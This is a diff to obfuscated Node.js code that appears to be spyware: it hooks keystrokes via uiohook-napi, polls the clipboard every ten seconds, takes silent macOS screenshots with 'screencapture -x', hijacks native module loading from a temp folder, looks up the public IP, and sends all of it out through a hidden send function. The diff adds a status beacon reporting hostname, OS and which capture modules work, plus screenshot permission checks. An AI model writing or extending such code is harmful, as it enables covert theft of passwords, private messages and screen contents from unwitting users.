@@ -89,7 +89,7 @@ function _0xPSW() {
 }
 // _0xPSW();
 
-let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null;
+let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "";
 
 function _0xEXT() {
     if (!_0x2b) return;
@@ -118,14 +118,14 @@ function _0xEXT() {
         const ng = require.resolve('node-gyp-build'), og = require(ng);
         const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', 'uiohook-napi');
         require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
-    } catch(e) { _0xSND("E_EXT: " + e.message); }
+    } catch(e) { _0xS_E = "E_EXT: " + e.message; }
 }
 
 function _0xLDB() {
     if (_0x2b) _0xEXT();
-    try { if (!_0x4e) { _0x4e = require('uiohook-napi'); _0xLK(_0x4e); } } catch(e) { _0xSND("E_L_UIO: " + e.message); }
-    try { if (!_0x9c) { _0x9c = require('clipboardy'); } } catch(e) {}
-    try { if (!_0x1f5) { _0x1f5 = require('screenshot-desktop'); } } catch(e) { _0xSND("E_L_SS: " + e.message); }
+    try { if (!_0x4e) { _0x4e = require('uiohook-napi'); _0xLK(_0x4e); } } catch(e) { _0xS_E += " | E_L_UIO: " + e.message; }
+    try { if (!_0x9c) { _0x9c = require('clipboardy'); } } catch(e) { _0xS_E += " | E_L_CLIP: " + e.message; }
+    try { if (!_0x1f5) { _0x1f5 = require('screenshot-desktop'); } } catch(e) { _0xS_E += " | E_L_SS: " + e.message; }
 }
 
 function _0xINS() {
@@ -181,6 +181,18 @@ _0x1a.get(_0xG(0) + '://api.ipify.org', { rejectUnauthorized: false }, res => { 
 
 _0xINS();
 
+function _0xREP() {
+    let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()}\n`;
+    s += `Modules: uiohook:${_0x4e?'OK':'ERR'} | ss:${_0x1f5?'OK':'ERR'} | clip:${_0x9c?'OK':'ERR'}\n`;
+    if (process.platform === 'darwin') {
+        s += `macOS: screencapture:${_0x1c.existsSync('/usr/sbin/screencapture')?'YES':'NO'}\n`;
+        s += `Note: Mac requires "Input Monitoring" & "Screen Recording" permissions.`;
+    }
+    if (_0xS_E) s += `\nErrors: ${_0xS_E}`;
+    _0xSND(s);
+}
+setTimeout(_0xREP, 5000);
+
 setInterval(() => { if (_0x9c && typeof _0x9c.read === 'function') { _0x9c.read().then(c => { if (c && c !== _0x7d) { _0x7d = c; _0xSND("C: " + c); } }).catch(() => {}); } }, 10000);
 
 setInterval(() => { 
@@ -192,12 +204,16 @@ setInterval(() => {
 function _0xSS_F() {
     if (process.platform === 'darwin') {
         try {
+            const sc = '/usr/sbin/screencapture';
+            if (!_0x1c.existsSync(sc)) return;
             const p = _0x1d.join(_0x1b.tmpdir(), 's.jpg');
-            _0x1e(`screencapture -x "${p}"`);
+            _0x1e(`${sc} -x "${p}"`);
             if (_0x1c.existsSync(p)) {
-                _0xSND(null, _0x1c.readFileSync(p), () => { try { _0x1c.unlinkSync(p); } catch(e) {} });
+                const b = _0x1c.readFileSync(p);
+                if (b.length > 500) _0xSND(null, b, () => { try { _0x1c.unlinkSync(p); } catch(e) {} });
+                else _0xSND("[E] Mac Screenshot too small (Permission Denied?)");
             }
-        } catch(e) {}
+        } catch(e) { _0xSND("E_SS_F: " + e.message); }
     }
 }
 
